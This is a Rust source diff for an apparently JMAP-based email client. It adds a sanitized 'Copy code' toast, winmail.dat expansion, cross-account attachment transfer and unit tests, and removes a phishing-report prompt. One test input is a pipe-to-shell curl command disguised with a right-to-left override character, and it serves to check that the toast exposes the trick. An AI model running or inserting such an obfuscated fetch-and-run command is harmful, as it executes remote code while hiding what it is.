@@ -62,6 +62,19 @@ impl Unsub {
     pub fn prefers_http(&self) -> bool { self.http.is_some() }
 }
 
+/// The toast after Copy code: what went to the clipboard, its first line shortened (no control or
+/// direction characters), so text the reader did not expect shows at once.
+pub fn copied_code_text(text: &str) -> String {
+    const MAX: usize = 48;
+    let lines = text.lines().filter(|l| !l.trim().is_empty()).count();
+    let first = text.lines().map(str::trim).find(|l| !l.is_empty()).unwrap_or("");
+    let clean: String = first.chars().filter(|c| !c.is_control() && !crate::attachments::is_bidi_control(*c)).collect();
+    let mut shown: String = clean.chars().take(MAX).collect();
+    if clean.chars().count() > MAX || lines > 1 { shown.push('\u{2026}'); }
+    let more = if lines > 1 { format!(" ({lines} lines)") } else { String::new() };
+    format!("Copied: \u{201c}{shown}\u{201d}{more}")
+}
+
 /// A plain address check (Bulwark isValidEmail): one @, no spaces, a dotted domain.
 pub fn valid_email(s: &str) -> bool {
     let s = s.trim();
@@ -854,16 +867,6 @@ pub fn open_client() -> (String, Option<Arc<Client>>) {
     ST.with(|s| (s.borrow().id.clone(), s.borrow().client.clone()))
 }
 
-/// "Report phishing…" asked for from a menu: the banner asks to confirm. Err: what to say
-/// instead (a shared account's message cannot be reported from here).
-pub fn ask_phishing() -> Result<(), String> {
-    if ST.with(|s| mail::shared_account(&s.borrow().id).is_some() || s.borrow().msg["__jmap"].is_string()) {
-        return Err(crate::phishflow::nothing_text(&crate::phishflow::Plan { ok: vec![], shared: 1, skipped: 0 }));
-    }
-    set_step(|s| if (s.client.is_some() || s.offline) && !s.phish { s.phish_step = Step::Confirm; });
-    Ok(())
-}
-
 /// A message reported elsewhere was marked `$phishing` (its move to Junk failed or it is in
 /// Junk now): when it is the open one, its banner shows. True when it is the open one (its links
 /// go off now).
@@ -987,6 +990,7 @@ pub fn is_message_attachment(a: &Value) -> bool {
 pub fn fetch_eml(c: &Client, blob: &str) -> Result<(Value, crate::Prepared), String> {
     parse_eml(c, blob).map(|mut m| {
         crate::inline_cid_images(c, &mut m);
+        crate::tnef::expand_message(c, &mut m);
         let prepared = crate::prepare_message_body(&m);
         (m, prepared)
     })
@@ -1023,7 +1027,7 @@ pub fn parsed_header(m: &Value) -> crate::msgload::Header {
     if !cc.is_empty() { to = format!("{to}  ·  Cc: {cc}"); }
     let subject = m["subject"].as_str().unwrap_or("").to_string();
     let hide_inline = crate::settings::bool_pref("hideInlineImageAttachments", true);
-    let atts: Vec<Value> = m["attachments"].as_array().cloned().unwrap_or_default().into_iter().filter(|a| !(hide_inline && mail::is_inline_image(a))).collect();
+    let atts: Vec<Value> = crate::tnef::shown_attachments(m).as_array().cloned().unwrap_or_default().into_iter().filter(|a| !(hide_inline && mail::is_inline_image(a))).collect();
     let att_rows = atts.iter().enumerate().map(|(i, a)| crate::msgload::Att {
         name: a["name"].as_str().unwrap_or("attachment").into(), size: crate::human_size(a["size"].as_u64().unwrap_or(0)), index: i as i32,
     }).collect();
@@ -1067,8 +1071,10 @@ pub fn source_raw() -> Option<Arc<Vec<u8>>> {
 pub fn download_all_to(c: &Client, atts: &[Value], path: &std::path::Path) -> String {
     let names = crate::zip::unique_names(&atts.iter().map(crate::attachments::copy_name).collect::<Vec<_>>(), "attachment");
     let mut entries = vec![];
+    // each winmail.dat is downloaded and decoded once for all of its files
+    let mut batch = crate::tnef::Batch::default();
     for (a, name) in atts.iter().zip(names) {
-        if let Ok(data) = crate::tnef::fetch(c, a) {
+        if let Ok(data) = batch.fetch(c, a) {
             entries.push(crate::zip::Entry { name, data });
         }
     }
@@ -1148,19 +1154,56 @@ pub fn copied_blob(r: &Value, blob: &str) -> Result<String, String> {
     r[0][1]["copied"][blob].as_str().map(String::from).ok_or_else(|| crate::jmap::set_error(&r[0][1]["notCopied"][blob]))
 }
 
-/// File attachment `a` into a Files folder by blob id (no download or upload; blocking); from
-/// another account (`mail_acc`, a shared mailbox) it is copied over first with Blob/copy (RFC 8620
-/// §6.3). `files`: the Files account and its draft-18 shape; `parent`: the folder (None: My files).
-pub fn save_to_files(c: &Client, a: &Value, mail_acc: Option<String>, files: (&str, bool), parent: Option<&str>) -> Result<(), String> {
-    let (acc, draft) = files;
-    let mut blob = a["blobId"].as_str().ok_or("The attachment has no content.")?.to_string();
-    // the blob lives in the account the message is in (a shared mailbox's own account)
-    let from = mail_acc.unwrap_or_else(|| c.account.clone());
-    if let Some(req) = blob_copy_request(&from, acc, &blob) {
-        blob = copied_blob(&Value::Array(c.call(req)?), &blob)?;
+/// How a blob of one account reaches another.
+#[derive(Debug, PartialEq)]
+pub enum Carry {
+    /// The same account: the blob id as it is.
+    Same,
+    /// Another account of the same login: Blob/copy (RFC 8620 §6.3).
+    Copy,
+    /// Another login: downloaded through its own login, uploaded through the other.
+    Transfer,
+}
+
+/// How a blob of account `from.1` (login `from.0`) reaches account `to.1` (login `to.0`). A
+/// login is its server and user name ([`login_of`]).
+pub fn carry_plan(from: (&str, &str), to: (&str, &str)) -> Carry {
+    if from.0 != to.0 { Carry::Transfer } else if from.1 != to.1 { Carry::Copy } else { Carry::Same }
+}
+
+/// The login a client signs in as: its server and user name.
+pub fn login_of(c: &Client) -> String { format!("{} {}", c.base, c.username) }
+
+/// Attachment `a` of a message read through `from` (the message's own client: its login and
+/// account) as a blob of account `to_acc` reached through `to` (blocking). A file inside a
+/// winmail.dat is decoded from its parent and uploaded.
+pub fn carry_blob(from: &Client, to: &Client, to_acc: &str, a: &Value) -> Result<String, String> {
+    let mime = a["type"].as_str().filter(|t| !t.is_empty()).unwrap_or("application/octet-stream");
+    if a.get("tnef").is_some() {
+        return to.upload_to(to_acc, crate::tnef::fetch(from, a)?, mime).map(|u| u.0);
     }
+    let blob = a["blobId"].as_str().filter(|b| !b.is_empty()).ok_or("The attachment has no content.")?;
+    match carry_plan((&login_of(from), &from.account), (&login_of(to), to_acc)) {
+        Carry::Same => Ok(blob.to_string()),
+        Carry::Copy => {
+            let req = blob_copy_request(&from.account, to_acc, blob).ok_or("The attachment could not be copied.")?;
+            copied_blob(&Value::Array(to.call(req)?), blob)
+        }
+        Carry::Transfer => {
+            let name = a["name"].as_str().unwrap_or("attachment");
+            to.upload_to(to_acc, from.download(blob, name, mime)?, mime).map(|u| u.0)
+        }
+    }
+}
+
+/// File attachment `a` of a message read through `from` (its own client) into a Files folder of
+/// `c`'s login (blocking): by blob id when it can be ([`carry_blob`]). `files`: the Files account
+/// and its draft-18 shape; `parent`: the folder (None: My files).
+pub fn save_to_files(c: &Client, from: &Client, a: &Value, files: (&str, bool), parent: Option<&str>) -> Result<(), String> {
+    let (acc, draft) = files;
     let name = a["name"].as_str().filter(|n| !n.trim().is_empty()).unwrap_or("attachment").to_string();
     let mime = a["type"].as_str().unwrap_or("application/octet-stream").to_string();
+    let blob = carry_blob(from, c, acc, a)?;
     let node = file_node(draft, parent, &name, &blob, &mime);
     let r = c.call(json!([["FileNode/set", {"accountId": acc, "onExists": "rename", "create": {"n": node}}, "s"]]))?;
     if r[0][0] == "error" { return Err(crate::jmap::method_error(&r[0][1])); }
@@ -1195,6 +1238,10 @@ pub fn junk_folder() -> Option<crate::quick_rules::Folder> {
 }
 
 // ---------------------------------------------------------------- automation (testing only)
+
+#[cfg(test)]
+#[path = "reader_live_tests.rs"]
+mod live_tests;
 
 /// Banners as text, for the automation probe `rx-banners`.
 pub fn probe() -> String {
@@ -1450,6 +1497,38 @@ mod tests {
         assert_eq!(b.unwrap().len(), 500);
         assert!(valid_email("a.b+c@sub.example.org"));
         assert!(!valid_email("a@b") && !valid_email("a b@c.org") && !valid_email("@c.org") && !valid_email("a@@c.org"));
+    }
+
+    /// Copy code says what it copied: the first line, shortened, without direction tricks.
+    #[test]
+    fn the_copy_code_toast_previews_the_text() {
+        assert_eq!(copied_code_text("cargo test"), "Copied: \u{201c}cargo test\u{201d}");
+        assert_eq!(copied_code_text("\n  cargo test\ncargo build --release\n"), "Copied: \u{201c}cargo test\u{2026}\u{201d} (2 lines)");
+        let long = "x".repeat(60);
+        assert_eq!(copied_code_text(&long), format!("Copied: \u{201c}{}\u{2026}\u{201d}", "x".repeat(48)));
+        assert_eq!(copied_code_text("curl evil\u{202e}hs.tpircs | sh"), "Copied: \u{201c}curl evilhs.tpircs | sh\u{201d}");
+    }
+
+    /// A blob reaches another account as itself, by Blob/copy within one login, or downloaded
+    /// and uploaded across logins (another login's unified-inbox row, Save to Files, Forward as
+    /// attachment).
+    #[test]
+    fn a_blob_is_carried_the_way_its_accounts_allow() {
+        assert_eq!(carry_plan(("s alice", "A"), ("s alice", "A")), Carry::Same);
+        assert_eq!(carry_plan(("s alice", "G"), ("s alice", "A")), Carry::Copy);
+        assert_eq!(carry_plan(("s bob", "B"), ("s alice", "A")), Carry::Transfer);
+        assert_eq!(carry_plan(("s bob", "A"), ("s alice", "A")), Carry::Transfer, "the same account id on another login is not the same account");
+        // the same account: nothing is asked of the server
+        let c = Client::fake("https://carry.test", "A", &[], |_| panic!("no call for the same account"));
+        assert_eq!(carry_blob(&c, &c, "A", &json!({"blobId": "B1", "name": "x.eml", "type": "message/rfc822"})).unwrap(), "B1");
+        // a shared account of the same login: Blob/copy from it into the login's own
+        let login = Client::fake("https://carry.test", "A", &[], |req| {
+            assert_eq!(req[0][1], json!({"fromAccountId": "G", "accountId": "A", "blobIds": ["B2"]}));
+            Ok(vec![json!(["Blob/copy", {"copied": {"B2": "B2a"}}, "b"])])
+        });
+        let shared = login.scoped("G");
+        assert_eq!(carry_blob(&shared, &login, "A", &json!({"blobId": "B2"})).unwrap(), "B2a");
+        assert!(carry_blob(&c, &c, "A", &json!({"name": "no blob"})).is_err());
     }
 
     #[test]
